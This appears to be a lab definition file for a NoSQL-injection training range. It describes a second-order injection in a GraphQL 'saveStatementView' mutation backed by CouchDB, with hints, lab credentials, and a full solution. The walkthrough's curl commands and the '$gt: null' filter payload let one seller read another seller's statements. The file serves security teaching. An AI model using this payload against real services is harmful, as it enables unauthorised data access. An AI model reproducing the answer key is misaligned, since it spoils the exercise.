@@ -1,0 +1,101 @@
+# GQL-06: A saved view for later. Lab data for the NoSQLi Range academy.
+id: GQL-06
+order: 45
+title: A saved view for later
+category: graphql-api
+technique: second-order
+api: graphql
+api_entry: http://127.0.0.1:8680/graphql (introspection on; the mobile app uses /graphql/app)
+difficulty: Advanced
+engine: couchdb
+engine_version: CouchDB 3.5.3 (Mango)
+cwe:
+  primary: CWE-943
+  related:
+  - CWE-639
+summary: saveStatementView stores a JSON filter after checking only that a text seller_id is yours. The nested statements field of the
+  view later spreads the stored filter over your seller id in a Mango query across every partition.
+scenario: Seller Hub sellers save statement views with saveStatementView(name, filter) and read them later through me { statementViews
+  { statements { … } } }. {northwind} is another seller on the same Seller Hub.
+objective: Get Northwind Pottery's statements through a saved view.
+application:
+  feature: 'Marketplace API: Mutation.saveStatementView, then Viewer.statementViews.statements'
+  route: POST /graphql (signed in as a seller)
+  vulnerable_parameter: filter (JSON scalar), stored
+  other_parameters:
+  - name
+  query_context: 'Stored as sent; later the Mango selector { type, seller_id: <you>, ...filter } over every partition'
+  start: /marketplace
+query:
+  vulnerable: 'POST /nm2_sellerhub_gql06/_find {"selector": {"type": "statement", "seller_id": {"$gt": null}, "period": "2026-06"},
+    "limit": 100}'
+  secure: 'POST /nm2_sellerhub_gql06/_partition/S-1043/_find {"selector": {"type": "statement", "period": {"$eq": "2026-06"}}, "limit":
+    100}'
+learning_objectives:
+- Follow data from a mutation to a nested resolver that uses it later.
+- See why a check on save does not protect a query built later.
+prerequisites:
+- SEC-01 and CDB-02 help.
+- curl, or any GraphQL client (GraphiQL, Insomnia, Postman).
+accounts:
+- username: seller@copperleaf.example
+  password: Copperleaf-2026
+  role: Seller S-1043 Copperleaf Home (you)
+completion:
+  rule: target_documents_returned
+  condition: A saved statement view returned Northwind Pottery's statements to another seller.
+  evidence: The shop reports the ids of the statements it returned; the validator compares them with Northwind Pottery's documents.
+reset:
+  procedure: Deletes and recreates the partitioned CouchDB database nm2_sellerhub_gql06 with a new member password, and rebuilds nm2_lab_gql06
+    (saved views included). Your progress is kept.
+  scope:
+  - mongodb
+  - couchdb
+secure_implementation:
+  reference: services/shop/src/features/graphql.js (region NM2:GQL-06 secure, saveView and viewStatements)
+  summary: A view stores only period or from/to as YYYY-MM strings; its statements are read in your own partition with a selector built
+    from them.
+code:
+  region: NM2:GQL-06
+  vulnerable: services/shop/src/vulnerable/gql06-statement-views.js
+  secure: services/shop/src/features/graphql.js
+source_to_sink:
+- 'Source: filter of saveStatementView (stored in statement_views).'
+- 'Check at save: a text seller_id must be yours.'
+- 'Sink, later: POST /<db>/_find with { type, seller_id: <you>, ...filter } in StatementView.statements.'
+root_cause: 'The stored filter is trusted when the view runs: it may hold operators and replace the seller scope, and the query is not
+  limited to the seller''s partition.'
+remediation:
+- Validate the filter against its documented shape when it is saved, and build the selector from typed values when it runs.
+- Query the seller's own partition.
+hints:
+- Save a view and read it back through me { statementViews { statements } }.
+- A text seller_id is refused when you save. What about one that is not text?
+- '{"$gt": null} matches every seller id; add a period to stay under 100 statements.'
+solution:
+  walkthrough:
+  - text: 'Sign in to Seller Hub as Copperleaf Home in the browser where you launched the lab, then copy the Cookie header of any NexaMart2
+      request into a shell variable:'
+    code: C='nexamart2_lab=…; nexamart2_build=vulnerable; nexamart2_sid=…'
+  - text: 'Another seller''s id as text is refused ("A view can only show your own statements."):'
+    code: |-
+      curl -s -H "Cookie: $C" -H 'Content-Type: application/json' \
+        --data-binary @- http://127.0.0.1:8680/graphql <<'JSON'
+      {"query": "mutation($f: JSON!) { saveStatementView(name: \"June, all sellers\", filter: $f) { id name } }", "variables": {"f": {"seller_id": "S-1187"}}}
+      JSON
+  - text: 'Save a view whose seller_id is "greater than null", for June:'
+    code: |-
+      curl -s -H "Cookie: $C" -H 'Content-Type: application/json' \
+        --data-binary @- http://127.0.0.1:8680/graphql <<'JSON'
+      {"query": "mutation($f: JSON!) { saveStatementView(name: \"June, all sellers\", filter: $f) { id name } }", "variables": {"f": {"seller_id": {"$gt": null}, "period": "2026-06"}}}
+      JSON
+  - text: 'Read your views; the stored filter runs now:'
+    code: |-
+      curl -s -H "Cookie: $C" -H 'Content-Type: application/json' \
+        --data-binary @- http://127.0.0.1:8680/graphql <<'JSON'
+      {"query": "{ me { statementViews { name statements { id seller period net } } } }"}
+      JSON
+  - text: 'Every seller''s June statement is listed, Northwind Pottery''s (S-1187) included, and the lab is solved. In the secure build
+      the view is refused: "filter takes period, or from and to (YYYY-MM)."'
+database_notes: 'In CouchDB collation null sorts first, so {"$gt": null} matches every seller id.'
+regression_test: tests/e2e/test_labs.py::test_exploit[GQL-06-vulnerable]
